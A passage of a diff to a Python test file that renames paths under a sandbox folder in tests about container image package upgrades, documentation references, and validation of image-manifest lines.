     alpine = next(line for line in scout.splitlines() if line.startswith("- **Alpine packages.**"))
     for bullet in (builder, alpine):
         assert "`tests/live/images/wrapper-probe/Dockerfile`" in bullet, f"the raise step {bullet[:40]!r} does not name the wrapper probe's Dockerfile"
-    assert "the five `FROM` lines name one image" in builder and "`zap-active/Dockerfile`" in builder
+    assert "the five `FROM` lines name one image" in builder and "`containers/zap-active/Dockerfile`" in builder
 
 
 def _raised(folder: str) -> list[str]:
@@ -2389,13 +2388,13 @@ def _raised(folder: str) -> list[str]:
 def test_the_wrapper_probe_raises_the_packages_its_base_carries_as_the_holder_and_the_guard_do():
     # All three images keep busybox on the same Alpine base. The probe's took the base as it came, so a scan found the 15
     # Critical and High flaws the holder's upgrade closes, and Dependabot does not watch this folder.
-    raised = _raised("holder")
+    raised = _raised("sandbox/holder")
     assert {p.split("=")[0] for p in raised} == {"libcrypto3", "libssl3", "zlib", "busybox", "busybox-binsh", "ssl_client"}
     assert _raised("tests/live/images/wrapper-probe") == raised
-    assert [p for p in _raised("guard") if not p.startswith("iptables=")] == raised
+    assert [p for p in _raised("sandbox/guard") if not p.startswith("iptables=")] == raised
     scout = (REPO / "docs" / "tools" / "scout.md").read_text()
     alpine = next(line for line in scout.splitlines() if line.startswith("- **Alpine packages.**"))
-    assert "raises the packages `holder/Dockerfile` and `guard/Dockerfile` raise" in alpine
+    assert "raises the packages `sandbox/holder/Dockerfile` and `sandbox/guard/Dockerfile` raise" in alpine
 
 
 # --- The docker build and the third-party image id inspect are named in flight -----------
@@ -2622,7 +2621,7 @@ def _lanes_holds(monkeypatch, names, saved):
     return ids
 
 
-# What vm/knight-net.sh load accepts of one manifest line, as its own checks read it.
+# What sandbox/vm/knight-net.sh load accepts of one manifest line, as its own checks read it.
 NET_MANIFEST_LINE = re.compile(r"(?P<sha>[0-9a-f]{64})  (?P<file>[A-Za-z0-9][A-Za-z0-9._-]*\.tar)  (?P<id>sha256:[0-9a-f]{64})")
 
 
@@ -2645,7 +2644,7 @@ def test_export_writes_one_manifest_line_per_tar_with_its_sha256_and_image_id(tm
     by_tag = {}
     for line in lines:
         m = NET_MANIFEST_LINE.fullmatch(line)
-        assert m, f"vm/knight-net.sh load would refuse {line!r}"
+        assert m, f"sandbox/vm/knight-net.sh load would refuse {line!r}"
         tar = folder / m["file"]
         assert tar.is_file() and not tar.is_symlink()
         assert hashlib.sha256(tar.read_bytes()).hexdigest() == m["sha"]
@@ -2747,9 +2746,9 @@ def test_read_net_manifest_refuses_a_file_it_cannot_decode(tmp_path):
 
 @pytest.mark.parametrize(("line", "match"), [
     # A bad first field, with a valid tar and id: the quoted line proves the message is the line, not a fallback.
-    (f"xyzbad  knight-zap-1.tar  sha256:{'b' * 64}", r"holds a line vm/knight-net\.sh build refuses: .*xyzbad"),
+    (f"xyzbad  knight-zap-1.tar  sha256:{'b' * 64}", r"holds a line sandbox/vm/knight-net\.sh build refuses: .*xyzbad"),
     # A bad tar name, with a valid digest and id.
-    (f"{'a' * 64}  bad*tar  sha256:{'b' * 64}", r"holds a line vm/knight-net\.sh build refuses:"),
+    (f"{'a' * 64}  bad*tar  sha256:{'b' * 64}", r"holds a line sandbox/vm/knight-net\.sh build refuses:"),
 ])
 def test_read_net_manifest_refuses_a_malformed_line(tmp_path, line, match):
     # 797, 798, 799: a line that is not "<sha>  <tar>  <id>" is refused, quoting the line.
